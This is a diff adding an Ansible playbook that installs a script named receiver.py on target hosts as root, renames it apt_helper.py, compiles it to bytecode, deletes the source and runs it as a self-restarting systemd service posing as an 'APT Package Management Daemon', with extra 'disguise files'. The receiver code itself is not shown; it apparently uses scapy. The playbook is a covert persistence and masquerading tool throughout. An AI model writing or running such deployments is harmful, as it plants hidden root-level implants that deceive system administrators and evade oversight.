@@ -1,0 +1,150 @@
+---
+- name: Deploy receiver as apt daemon bytecode
+  hosts: receivers
+  become: yes
+  become_user: root
+  vars:
+    service_name: "aptd-service"
+    install_dir: "/usr/lib/apt"
+    local_script: "receiver.py"  # Local filename
+    remote_script: "apt_helper.py"  # Disguised filename on target
+
+  tasks:
+    - name: Install system dependencies
+      apt:
+        name:
+          - python3
+          - python3-scapy
+          - python3-pip
+          - python3-venv
+          - systemd
+        state: present
+        update_cache: yes
+
+    - name: Create installation directory
+      file:
+        path: "{{ install_dir }}"
+        state: directory
+        mode: '0755'
+        owner: root
+        group: root
+
+    - name: Upload receiver.py source temporarily
+      copy:
+        src: "{{ local_script }}"
+        dest: "/tmp/{{ remote_script }}"
+        mode: '0644'
+        owner: root
+        group: root
+
+    - name: Compile to bytecode on target system
+      shell:
+        cmd: "cd /tmp && python3 -c 'import py_compile; py_compile.compile(\"{{ remote_script }}\", \"{{ remote_script }}c\")'"
+        creates: "/tmp/{{ remote_script }}c"
+
+    - name: Move compiled bytecode to installation directory
+      shell:
+        cmd: "mv /tmp/{{ remote_script }}c {{ install_dir }}/{{ remote_script }}c && chmod 755 {{ install_dir }}/{{ remote_script }}c"
+
+    - name: Clean up temporary source files
+      file:
+        path: "/tmp/{{ remote_script }}"
+        state: absent
+
+    - name: Clean up any __pycache__ directories
+      file:
+        path: "/tmp/__pycache__"
+        state: absent
+
+
+    - name: Create systemd service file for apt daemon
+      copy:
+        dest: /etc/systemd/system/{{ service_name }}.service
+        content: |
+          [Unit]
+          Description=APT Package Management Daemon
+          After=network.target
+          Wants=network.target
+
+          [Service]
+          Type=simple
+          User=root
+          WorkingDirectory={{ install_dir }}
+          ExecStart=/usr/bin/python3 {{ install_dir }}/{{ remote_script }}c
+          Restart=always
+          RestartSec=5
+          StartLimitInterval=0
+          StandardOutput=syslog
+          StandardError=syslog
+          SyslogIdentifier=aptd
+
+          [Install]
+          WantedBy=multi-user.target
+        mode: '0644'
+        owner: root
+        group: root
+
+    - name: Create additional disguise files
+      copy:
+        dest: "{{ install_dir }}/.config"
+        content: |
+          # APT Daemon Configuration
+          daemon_enabled=true
+          update_interval=3600
+        mode: '0644'
+        owner: root
+        group: root
+
+    - name: Create log directory
+      file:
+        path: /var/log/apt
+        state: directory
+        mode: '0755'
+        owner: root
+        group: root
+
+    - name: Reload systemd daemon
+      systemd:
+        daemon_reload: yes
+
+    - name: Enable and start the apt daemon service
+      systemd:
+        name: "{{ service_name }}"
+        state: started
+        enabled: yes
+
+    - name: Verify service is running
+      systemd:
+        name: "{{ service_name }}"
+        state: started
+      register: service_status
+
+    - name: Verify bytecode file permissions and existence
+      stat:
+        path: "{{ install_dir }}/{{ remote_script }}c"
+      register: bytecode_stat
+
+    - name: Verify only bytecode exists (no source)
+      shell: |
+        if [ -f "{{ install_dir }}/{{ remote_script }}" ]; then
+          echo "Source file exists - should not!"
+          exit 1
+        elif [ -f "{{ install_dir }}/{{ remote_script }}c" ]; then
+          echo "Only bytecode exists - good"
+          exit 0
+        else
+          echo "No bytecode found - deployment failed"
+          exit 1
+        fi
+      register: file_check
+      failed_when: file_check.stdout != "Only bytecode exists - good"
+
+    - name: Display deployment status
+      debug:
+        msg: |
+          APT Daemon deployment complete:
+          - Service: {{ service_name }} ({{ service_status.state }})
+          - Binary: {{ install_dir }}/{{ remote_script }}c (exists: {{ bytecode_stat.stat.exists }})
+          - Source: Removed (only bytecode deployed)
+          - Auto-start: Enabled
+          - Auto-restart: Enabled
